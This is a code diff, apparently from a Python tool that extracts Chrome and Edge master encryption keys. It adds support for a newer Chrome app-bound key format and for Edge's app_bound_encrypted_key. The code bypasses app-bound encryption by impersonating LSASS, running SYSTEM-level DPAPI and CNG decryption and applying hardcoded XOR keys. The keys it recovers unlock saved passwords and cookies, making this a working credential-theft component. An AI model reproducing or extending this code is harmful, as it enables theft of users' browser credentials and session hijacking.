@@ -23,7 +23,7 @@ def parse_key_blob(blob):
         data['iv'] = buf.read(12)
         data['ciphertext'] = buf.read(32)
         data['tag'] = buf.read(16)
-    elif data['flag'] == 3:
+    elif data['flag'] in [3, 4]:
         data['encrypted_key'] = buf.read(32)
         data['iv'] = buf.read(12)
         data['ciphertext'] = buf.read(32)
@@ -40,13 +40,18 @@ def derive_master_key(data):
     if data['flag'] in [1, 2]:
         key = bytes.fromhex(keys[data['flag']])
         cipher = AES.new(key, AES.MODE_GCM, nonce=data['iv']) if data['flag'] == 1 else ChaCha20_Poly1305.new(key=key, nonce=data['iv'])
-    elif data['flag'] == 3:
-        xor_key = bytes.fromhex("CCF8A1CEC56605B8517552BA1A2D061C03A29E90274FB2FCF59BA4B75C392390")
+    elif data['flag'] in [3, 4]:
+        if data['flag'] == 3:            # Chrome < 157
+            key_name = "Google Chromekey1"
+            xor_key = bytes.fromhex("CCF8A1CEC56605B8517552BA1A2D061C03A29E90274FB2FCF59BA4B75C392390")
+        else:                            # flag == 4, Chrome 157+
+            key_name = "Google Chromekey2"
+            xor_key = bytes.fromhex("208A6DA7114A44E6B463114BD9DA397E939ADEFEDBF4588117926B0F2C503158")
         with impersonate_lsass():
-            dec_key = decrypt_with_cng(data['encrypted_key'])
+            dec_key = decrypt_with_cng(data['encrypted_key'], key_name=key_name)
         xored_key = bytes([a ^ b for a, b in zip(dec_key, xor_key)])
         cipher = AES.new(xored_key, AES.MODE_GCM, nonce=data['iv'])
-    
+
     return cipher.decrypt_and_verify(data['ciphertext'], data['tag'])
 
 
@@ -68,7 +73,17 @@ def get_master_key(browser_path, browser_name):
             blob = dpapi_unprotect(dpapi_unprotect(enc_key, system=True))
             return derive_master_key(parse_key_blob(blob))
         
-        # Edge uses encrypted_key
+        if browser_name == "Edge" and "app_bound_encrypted_key" in os_crypt:
+            enc_key = binascii.a2b_base64(os_crypt["app_bound_encrypted_key"])[4:]
+            blob = dpapi_unprotect(dpapi_unprotect(enc_key, system=True))
+            buf = io.BytesIO(blob)
+            header_len = struct.unpack('<I', buf.read(4))[0]
+            buf.read(header_len)
+            content_len = struct.unpack('<I', buf.read(4))[0]
+            content = buf.read(content_len)
+            if len(content) == 32:
+                return content
+
         if browser_name == "Edge" and "encrypted_key" in os_crypt:
             encrypted_key = b64decode(os_crypt["encrypted_key"])[5:]
             return win32crypt.CryptUnprotectData(encrypted_key, None, None, None, 0)[1]
